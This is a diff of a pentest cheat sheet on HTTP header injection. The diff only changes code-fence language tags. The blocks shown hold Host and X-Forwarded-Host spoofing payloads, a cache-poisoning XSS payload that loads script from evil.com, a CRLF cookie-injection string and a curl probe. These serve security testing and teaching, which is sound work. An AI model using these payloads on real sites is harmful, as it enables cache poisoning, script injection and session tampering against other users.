@@ -52,7 +52,7 @@ HTTP header injection occurs when input alters an HTTP field value or creates ad
 {% endcode %}
 
 {% code title="Raw byte context: JSON field, gRPC-gateway, header reflection without decode" overflow="wrap" %}
-```text
+```http
 
 X-Injected: 1
 ```
@@ -125,45 +125,45 @@ X-Injected: 1
 <summary>Host Header Attacks</summary>
 
 {% code title="App reflects Host into emails/links without validation" overflow="wrap" %}
-```text
+```http
 Host: evil-attacker.com
 ```
 {% endcode %}
 
 {% code title="Reverse-proxy-aware frameworks that trust XFH" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil-attacker.com
 ```
 {% endcode %}
 
 {% code title="Dual-header: legit Host for routing, XFH for the payload" overflow="wrap" %}
-```text
+```http
 Host: target.com
 X-Forwarded-Host: evil.com
 ```
 {% endcode %}
 
 {% code title="Inconsistent URL parsing between validator and link builder" overflow="wrap" %}
-```text
+```http
 Host: target.com:@evil.com
 ```
 {% endcode %}
 
 {% code title="Fuzz the whole host-override header family" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com
 X-Forwarded-Port: 1337
 ```
 {% endcode %}
 
 {% code title="Apps with host-based trust / internal-only routing" overflow="wrap" %}
-```text
+```http
 Host: localhost
 ```
 {% endcode %}
 
 {% code title="Weak substring-based Host validation" overflow="wrap" %}
-```text
+```http
 Host: target.com.evil.com
 ```
 {% endcode %}
@@ -175,38 +175,38 @@ Host: target.com.evil.com
 <summary>Cache Poisoning via Headers</summary>
 
 {% code title="Mandatory safety step — keep impact to your own cache key" overflow="wrap" %}
-```text
+```http
 GET /?cb=rand123 HTTP/1.1
 X-Forwarded-Host: canary.attacker.com
 ```
 {% endcode %}
 
 {% code title="Header reflected into body/headers but excluded from cache key" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com  (unkeyed)
 ```
 {% endcode %}
 
 {% code title="XFH reflected unsanitized into HTML/JS" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com"><script>import('//evil.com/x.js')</script>
 ```
 {% endcode %}
 
 {% code title="Cacheable scheme-triggered redirect" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Scheme: http   +   X-Forwarded-Host: evil.com
 ```
 {% endcode %}
 
 {% code title="CRLF + unkeyed header = persistent, multi-user splitting" overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: evil.com%0d%0aSet-Cookie:%20poison=1
 ```
 {% endcode %}
 
 {% code title="Cache header limit &gt; origin limit" overflow="wrap" %}
-```text
+```http
 X-Metadata: AAAA...[~8KB]...AAAA
 ```
 {% endcode %}
@@ -224,7 +224,7 @@ Param Miner (Burp): Guess headers / Guess cookies
 {% endcode %}
 
 {% code title="One-liner reflection + key check" overflow="wrap" %}
-```text
+```bash
 curl -s -D - 'https://t/' -H 'X-Forwarded-Host: probe.attacker.com' -o /dev/null
 ```
 {% endcode %}
@@ -242,7 +242,7 @@ Read the response: X-Cache / CF-Cache-Status / Age / Vary
 {% endcode %}
 
 {% code title="Confirm cross-user persistence, not mere reflection" overflow="wrap" %}
-```text
+```http
 Set-Cookie: foo=bar; SameSite=None; Secure  ← check it's NOT cached
 ```
 {% endcode %}
